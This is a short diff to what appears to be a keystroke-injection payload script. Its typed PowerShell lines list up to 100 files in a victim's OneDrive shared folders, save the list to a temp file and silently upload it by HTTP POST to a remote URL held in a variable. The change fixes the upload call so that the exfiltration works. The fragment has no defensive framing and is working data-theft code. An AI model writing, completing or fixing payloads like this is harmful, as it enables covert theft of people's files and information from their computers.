@@ -15,5 +15,5 @@ STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBy
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$p="$env:USERPROFILE\OneDrive -
 STRING  *\Shared";Get-ChildItem $p -Recurse -Depth 2 -EA 0|Select -First 100 FullName|Out-File
-STRING  $env:TEMP\sh.txt -Encoding utf8;UD $env:TEMP+'\sh.txt'"
+STRING  $env:TEMP\sh.txt -Encoding utf8;UD ($env:TEMP+'\sh.txt')"
 ENTER
